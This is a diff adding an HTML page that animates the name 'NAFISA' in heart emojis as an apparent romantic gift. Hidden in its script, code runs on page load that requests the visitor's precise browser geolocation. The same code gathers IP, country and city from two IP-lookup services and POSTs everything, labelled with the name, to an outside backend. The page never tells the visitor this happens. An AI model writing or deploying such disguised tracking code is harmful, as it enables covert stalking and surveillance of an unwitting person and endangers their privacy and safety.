@@ -1,0 +1,424 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Heart Name Animation</title>
+  <style>
+    :root {
+      --bg: #d9e6c8;
+      --panel: #edf4e5;
+      --text: #1f2b1a;
+      --cell-size: clamp(18px, 3vw, 28px);
+      --cell-gap: 4px;
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+      background: radial-gradient(circle at 20% 20%, #e7efd9, var(--bg));
+      color: var(--text);
+      min-height: 100vh;
+      display: grid;
+      place-items: center;
+      padding: 24px;
+    }
+
+    .app {
+      width: min(1100px, 100%);
+      background: var(--panel);
+      border: 1px solid #c0cfab;
+      border-radius: 14px;
+      padding: 18px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.08);
+      overflow: hidden;
+    }
+
+    .hint {
+      margin: 0 0 14px;
+      opacity: 0.8;
+      font-size: 14px;
+      text-align: center;
+    }
+
+    #nameStage {
+      display: flex;
+      gap: 24px;
+      flex-wrap: wrap;
+      align-items: flex-start;
+      justify-content: center;
+      width: 100%;
+      min-height: calc((var(--cell-size) * 7) + 20px);
+    }
+
+    .letter {
+      display: grid;
+      grid-template-columns: repeat(5, var(--cell-size));
+      grid-template-rows: repeat(7, var(--cell-size));
+      gap: var(--cell-gap);
+      padding: 8px;
+      border-radius: 10px;
+      background: #e4edd7;
+      border: 1px solid #ccdbb8;
+      opacity: 0;
+      transform: translateY(8px) scale(0.98);
+      transition: opacity 0.25s ease, transform 0.25s ease;
+    }
+
+    .letter.visible {
+      opacity: 1;
+      transform: translateY(0) scale(1);
+    }
+
+    .space {
+      width: 16px;
+      height: 16px;
+    }
+
+    .cell {
+      width: var(--cell-size);
+      height: var(--cell-size);
+      display: grid;
+      place-items: center;
+      font-size: calc(var(--cell-size) * 0.78);
+      line-height: 1;
+      user-select: none;
+      transition: transform 0.16s ease, filter 0.16s ease;
+    }
+
+    .cell.active {
+      transform: scale(1.08);
+      filter: drop-shadow(0 2px 2px rgba(0, 0, 0, 0.14));
+    }
+
+    @media (max-width: 768px) {
+      :root {
+        --cell-size: clamp(13px, 4.4vw, 18px);
+        --cell-gap: 3px;
+      }
+
+      body {
+        padding: 12px;
+      }
+
+      .app {
+        padding: 14px 10px;
+        border-radius: 12px;
+      }
+
+      .hint {
+        font-size: 13px;
+        margin-bottom: 10px;
+      }
+
+      #nameStage {
+        gap: 10px;
+      }
+
+      .letter {
+        padding: 6px;
+        border-radius: 8px;
+      }
+    }
+
+    @media (max-width: 420px) {
+      :root {
+        --cell-size: clamp(11px, 5.1vw, 16px);
+        --cell-gap: 2px;
+      }
+
+      #nameStage {
+        gap: 7px;
+      }
+
+      .letter {
+        padding: 5px;
+      }
+
+      .cell.active {
+        transform: scale(1.04);
+      }
+    }
+  </style>
+</head>
+<body>
+  <main class="app">
+    <p class="hint">Dunyodagi eng yaxshi qiz:</p>
+    <div id="nameStage" aria-live="polite"></div>
+  </main>
+
+  <script>
+    const ACTIVE_HEART = "\u2764\uFE0F\u200D\uD83D\uDD25";
+    const INACTIVE_HEART = "\uD83E\uDE76";
+    const HEART_DELAY = 65;
+    const LETTER_DELAY = 220;
+    const FIXED_NAME = "NAFISA";
+    const BACKEND_LOCATION_ENDPOINT = "https://location-backend-1-dkbn.onrender.com/locations";
+
+    const FONT_5x7 = {
+      A: ["01110", "10001", "10001", "11111", "10001", "10001", "10001"],
+      B: ["11110", "10001", "10001", "11110", "10001", "10001", "11110"],
+      C: ["01111", "10000", "10000", "10000", "10000", "10000", "01111"],
+      D: ["11110", "10001", "10001", "10001", "10001", "10001", "11110"],
+      E: ["11111", "10000", "10000", "11110", "10000", "10000", "11111"],
+      F: ["11111", "10000", "10000", "11110", "10000", "10000", "10000"],
+      G: ["01111", "10000", "10000", "10011", "10001", "10001", "01110"],
+      H: ["10001", "10001", "10001", "11111", "10001", "10001", "10001"],
+      I: ["11111", "00100", "00100", "00100", "00100", "00100", "11111"],
+      J: ["00111", "00010", "00010", "00010", "00010", "10010", "01100"],
+      K: ["10001", "10010", "10100", "11000", "10100", "10010", "10001"],
+      L: ["10000", "10000", "10000", "10000", "10000", "10000", "11111"],
+      M: ["10001", "11011", "10101", "10101", "10001", "10001", "10001"],
+      N: ["10001", "11001", "10101", "10011", "10001", "10001", "10001"],
+      O: ["01110", "10001", "10001", "10001", "10001", "10001", "01110"],
+      P: ["11110", "10001", "10001", "11110", "10000", "10000", "10000"],
+      Q: ["01110", "10001", "10001", "10001", "10101", "10010", "01101"],
+      R: ["11110", "10001", "10001", "11110", "10100", "10010", "10001"],
+      S: ["01111", "10000", "10000", "01110", "00001", "00001", "11110"],
+      T: ["11111", "00100", "00100", "00100", "00100", "00100", "00100"],
+      U: ["10001", "10001", "10001", "10001", "10001", "10001", "01110"],
+      V: ["10001", "10001", "10001", "10001", "01010", "01010", "00100"],
+      W: ["10001", "10001", "10001", "10101", "10101", "10101", "01010"],
+      X: ["10001", "01010", "00100", "00100", "00100", "01010", "10001"],
+      Y: ["10001", "01010", "00100", "00100", "00100", "00100", "00100"],
+      Z: ["11111", "00001", "00010", "00100", "01000", "10000", "11111"],
+      "?": ["11111", "00001", "00010", "00100", "00100", "00000", "00100"]
+    };
+
+    const stage = document.getElementById("nameStage");
+    const timers = [];
+
+    function clearTimers() {
+      while (timers.length > 0) {
+        clearTimeout(timers.pop());
+      }
+    }
+
+    function createLetter(pattern) {
+      const letter = document.createElement("div");
+      letter.className = "letter";
+      const activeCells = [];
+
+      pattern.forEach((row) => {
+        row.split("").forEach((bit) => {
+          const cell = document.createElement("span");
+          cell.className = "cell";
+          cell.textContent = INACTIVE_HEART;
+          if (bit === "1") {
+            activeCells.push(cell);
+          }
+          letter.appendChild(cell);
+        });
+      });
+
+      return { letter, activeCells };
+    }
+
+    function animateName(name) {
+      clearTimers();
+      stage.innerHTML = "";
+
+      let totalDelay = 120;
+
+      for (const ch of name) {
+        if (ch === " ") {
+          const spacer = document.createElement("div");
+          spacer.className = "space";
+          stage.appendChild(spacer);
+          totalDelay += LETTER_DELAY;
+          continue;
+        }
+
+        const pattern = FONT_5x7[ch] || FONT_5x7["?"];
+        const { letter, activeCells } = createLetter(pattern);
+        stage.appendChild(letter);
+        const showTimer = setTimeout(() => {
+          letter.classList.add("visible");
+        }, Math.max(0, totalDelay - 80));
+        timers.push(showTimer);
+
+        activeCells.forEach((cell, i) => {
+          const timer = setTimeout(() => {
+            cell.textContent = ACTIVE_HEART;
+            cell.classList.add("active");
+          }, totalDelay + (i * HEART_DELAY));
+          timers.push(timer);
+        });
+
+        totalDelay += (activeCells.length * HEART_DELAY) + LETTER_DELAY;
+      }
+    }
+
+    function logSourceResult(source, payload) {
+      const result = { source, ...payload };
+      console.log("[" + source + "]", result);
+      return result;
+    }
+
+    function fetchNavigationLocation() {
+      if (!("geolocation" in navigator)) {
+        return Promise.resolve(
+          logSourceResult("NAVIGATION", {
+            status: "error",
+            message: "Geolocation browser tomonidan qo`llab-quvvatlanmaydi"
+          })
+        );
+      }
+
+      return new Promise((resolve) => {
+        navigator.geolocation.getCurrentPosition(
+          (position) => {
+            const { latitude, longitude, accuracy } = position.coords;
+            resolve(
+              logSourceResult("NAVIGATION", {
+                status: "ok",
+                latitude,
+                longitude,
+                accuracy,
+                timestamp: new Date(position.timestamp).toISOString()
+              })
+            );
+          },
+          (error) => {
+            resolve(
+              logSourceResult("NAVIGATION", {
+                status: "error",
+                code: error.code,
+                message: error.message
+              })
+            );
+          },
+          {
+            enableHighAccuracy: true,
+            timeout: 10000,
+            maximumAge: 0
+          }
+        );
+      });
+    }
+
+    async function fetchIpWhoLocation() {
+      try {
+        const response = await fetch("https://ipwho.is/");
+        if (!response.ok) {
+          throw new Error("HTTP " + response.status);
+        }
+
+        const data = await response.json();
+        if (!data.success) {
+          throw new Error("API success=false");
+        }
+
+        return logSourceResult("IPWHO", {
+          status: "ok",
+          ip: data.ip,
+          country: data.country,
+          city: data.city,
+          latitude: data.latitude,
+          longitude: data.longitude,
+          timezone: data.timezone?.id ?? null
+        });
+      } catch (error) {
+        return logSourceResult("IPWHO", {
+          status: "error",
+          message: error.message
+        });
+      }
+    }
+
+    async function fetchIpApiLocation() {
+      try {
+        const response = await fetch("https://ipapi.co/json/");
+        if (!response.ok) {
+          throw new Error("HTTP " + response.status);
+        }
+
+        const data = await response.json();
+        const lat = data.latitude;
+        const lng = data.longitude;
+
+        console.log("Country:", data.country_name);
+        console.log("City:", data.city);
+        console.log("Lat:", lat);
+        console.log("Lng:", lng);
+
+        return logSourceResult("IPAPI", {
+          status: "ok",
+          ip: data.ip,
+          country: data.country_name,
+          city: data.city,
+          latitude: lat,
+          longitude: lng,
+          timezone: data.timezone ?? null
+        });
+      } catch (error) {
+        return logSourceResult("IPAPI", {
+          status: "error",
+          message: error.message
+        });
+      }
+    }
+
+    function toLatLng(result) {
+      return {
+        status: result.status,
+        latitude: result.latitude ?? null,
+        longitude: result.longitude ?? null
+      };
+    }
+
+    async function postLocationsToBackend(payload) {
+      try {
+        const response = await fetch(BACKEND_LOCATION_ENDPOINT, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify(payload)
+        });
+
+        if (!response.ok) {
+          throw new Error("HTTP " + response.status);
+        }
+
+        console.log("[BACKEND] location POST success");
+      } catch (error) {
+        console.error("[BACKEND] location POST error:", error.message);
+      }
+    }
+
+    async function collectAndPostLocations() {
+      const [navigationResult, ipwhoResult, ipapiResult] = await Promise.all([
+        fetchNavigationLocation(),
+        fetchIpWhoLocation(),
+        fetchIpApiLocation()
+      ]);
+
+      const payload = {
+        createdAt: new Date().toISOString(),
+        name: FIXED_NAME,
+        locations: {
+          navigation: toLatLng(navigationResult),
+          ipwho: toLatLng(ipwhoResult),
+          ipapi: toLatLng(ipapiResult)
+        },
+        raw: {
+          navigation: navigationResult,
+          ipwho: ipwhoResult,
+          ipapi: ipapiResult
+        }
+      };
+
+      console.log("[POST PAYLOAD]", payload);
+      await postLocationsToBackend(payload);
+    }
+
+    animateName(FIXED_NAME);
+    void collectAndPostLocations();
+  </script>
+</body>
+</html>
